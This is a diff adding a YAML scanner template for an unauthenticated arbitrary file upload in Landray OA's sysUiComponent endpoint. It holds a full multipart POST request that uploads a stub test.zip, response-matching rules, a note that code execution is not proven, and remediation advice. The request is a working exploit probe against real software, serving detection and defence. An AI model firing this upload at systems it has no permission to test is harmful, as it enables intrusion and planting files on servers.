@@ -1,0 +1,141 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0395
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /sys/ui/sys_ui_component/sysUiComponent.do?method=getThemeInfo&s_ajax=true
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=---------------------------15610248407689
+      Cookie: SESSION=YmI0OGMyZDQtZDE0NC00MTQ2LWJmMzMtNWE5NDMwOTYxM2Ex
+    PostData: |-
+      -----------------------------15610248407689
+      Content-Disposition: form-data; name="file"; filename="test.zip"
+      Content-Type: application/x-zip-compressed
+
+      PKx3;x4;x14;
+      -----------------------------15610248407689
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: test.zip
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - landray
+Tags:
+  - upload
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OAsysUiComponent 文件存在任意文件上传漏洞
+    Description: |-
+      直接访问路径，发现未授权文件上传 http://.com/sys/ui/sys_ui_component/sysUiComponent.do?method=upload
+      ![c9857f5370d4abd1547fa7cb1988a18a](https://github.com/wy876/POC/assets/139549762/ee361dae-cfa2-4eae-910f-501331731347)
+
+      ```
+      POST /sys/ui/sys_ui_component/sysUiComponent.do?method=getThemeInfo&s_ajax=true HTTP/1.1
+      Host: IP:PORT
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64; rv:52.0) Gecko/20100101 Firefox/52.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Accept-Language: zh-CN,zh;q=0.8,en-US;q=0.5,en;q=0.3
+      Accept-Encoding: gzip, deflate
+      X-Requested-With: XMLHttpRequest
+      Referer: http://.com/sys/ui/sys_ui_component/sysUiComponent.do?method=upload
+      Content-Length: 474
+      Content-Type: multipart/form-data; boundary=---------------------------15610248407689
+      Cookie: SESSION=YmI0OGMyZDQtZDE0NC00MTQ2LWJmMzMtNWE5NDMwOTYxM2Ex
+      DNT: 1
+      Connection: close
+
+      -----------------------------15610248407689
+      Content-Disposition: form-data; name="file"; filename="test.zip"
+      Content-Type: application/x-zip-compressed
+
+      PKx3;x4;x14;
+      -----------------------------15610248407689
+      ```
+      上传请求里带的文件名是 `test.zip`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="Landray-OA系统"
+  en:
+    Name: Landray OA sysUiComponent Arbitrary File Upload
+    Description: |-
+      Directly accessing the path reveals an unauthorized file upload at http://.com/sys/ui/sys_ui_component/sysUiComponent.do?method=upload
+      ![c9857f5370d4abd1547fa7cb1988a18a](https://github.com/wy876/POC/assets/139549762/ee361dae-cfa2-4eae-910f-501331731347)
+
+      ```
+      POST /sys/ui/sys_ui_component/sysUiComponent.do?method=getThemeInfo&s_ajax=true HTTP/1.1
+      Host: IP:PORT
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64; rv:52.0) Gecko/20100101 Firefox/52.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Accept-Language: zh-CN,zh;q=0.8,en-US;q=0.5,en;q=0.3
+      Accept-Encoding: gzip, deflate
+      X-Requested-With: XMLHttpRequest
+      Referer: http://.com/sys/ui/sys_ui_component/sysUiComponent.do?method=upload
+      Content-Length: 474
+      Content-Type: multipart/form-data; boundary=---------------------------15610248407689
+      Cookie: SESSION=YmI0OGMyZDQtZDE0NC00MTQ2LWJmMzMtNWE5NDMwOTYxM2Ex
+      DNT: 1
+      Connection: close
+
+      -----------------------------15610248407689
+      Content-Disposition: form-data; name="file"; filename="test.zip"
+      Content-Type: application/x-zip-compressed
+
+      PKx3;x4;x14;
+      -----------------------------15610248407689
+      ```
+      The file name carried in the upload request is `test.zip`, **and** a success status is returned with the file name echoed in the response body → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that the file was "accepted", which **does not mean it is executable** — proving getshell would require accessing the uploaded path afterwards (a second step), and the corpus does not provide that path, so it was not generated; if the target echoes the request body as-is (a form echo page), false positives will occur; please review manually.
+    Solution: Upload endpoints must enforce authentication and perform dual validation of whitelisted file extensions + Content-Type; rename uploaded files (do not keep the user-supplied file name) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: app="Landray-OA系统"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://mp.weixin.qq.com/s/xhwmFuItG8ZoiuGrwR5bnw
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
